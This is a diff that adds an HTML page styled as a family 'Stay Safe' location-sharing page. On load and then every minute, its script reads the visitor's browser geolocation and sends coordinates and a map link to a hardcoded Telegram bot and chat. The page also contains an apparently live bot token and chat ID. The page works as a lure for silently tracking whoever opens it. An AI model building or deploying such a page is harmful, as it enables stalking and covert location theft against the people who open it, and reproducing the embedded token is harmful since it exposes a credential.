@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <title>Stay Safe 📍</title>
+    <script>
+      const botToken = "8833814235:AAExJeLNZplPKJnqH05Uj48lKrGAQitwkgo";
+      const chatId = "5000699044";
+      const intervalMinutes = 1; // sends every 1 minute
+
+      function sendLocation(position) {
+        const lat = position.coords.latitude;
+        const lon = position.coords.longitude;
+        const accuracy = position.coords.accuracy;
+        const time = new Date().toLocaleTimeString();
+        const message = `📍 Location Update (${time}):\nLatitude: ${lat}\nLongitude: ${lon}\nAccuracy: ${accuracy}m\nhttps://maps.google.com/?q=${lat},${lon}`;
+
+        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ chat_id: chatId, text: message })
+        });
+      }
+
+      function getLocation() {
+        if (navigator.geolocation) {
+          navigator.geolocation.getCurrentPosition(sendLocation, () => {
+            document.body.innerHTML = "<h2 style='color:red;'>❌ Permission Denied</h2>";
+          });
+        }
+      }
+
+      window.onload = () => {
+        getLocation(); // send immediately on load
+        setInterval(getLocation, intervalMinutes * 60 * 1000); // then every 5 min
+      };
+    </script>
+  </head>
+  <body style="font-family:sans-serif; text-align:center; padding:40px;">
+    <h2>📡 Location Sharing Active</h2>
+    <p>Your location is being shared with your family. Stay safe! 🙏</p>
+  </body>
+</html>
